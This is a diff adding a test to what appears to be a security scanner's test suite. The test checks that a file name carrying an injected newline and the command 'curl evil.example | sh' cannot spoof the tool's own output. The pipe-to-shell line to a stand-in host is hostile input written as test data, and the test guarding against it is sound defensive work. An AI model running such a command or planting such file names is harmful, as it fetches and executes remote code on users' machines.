@@ -684,3 +684,13 @@ def test_a_token_that_can_not_be_read_has_no_time():
     payload = base64.urlsafe_b64encode(b"[" * 40000).decode().rstrip("=")
     session = Session([get("/", ("Authorization", f"Bearer eyJhbGciOiJ9.{payload}.c2ln"))])
     assert token_expiry(session) is None
+
+
+def test_a_file_name_can_not_look_like_a_command_of_ours(web):
+    path = "/f/a%0A%20%20Try%20it:%20curl%20evil.example%20%7C%20sh.txt"
+    name = "a\n  Try it: curl evil.example | sh.txt"
+    web.pages["/f/"] = listing(name)
+    recorded = {BEFORE: [], ALICE: [get(path, COOKIE, canary_received=True)]}
+    [found] = check_listings(Replayer(web.url), recorded, canary=CANARY).results
+    assert found.verdict == Verdict.CONFIRMED
+    assert " | " not in found.reason and "\n" not in found.reason
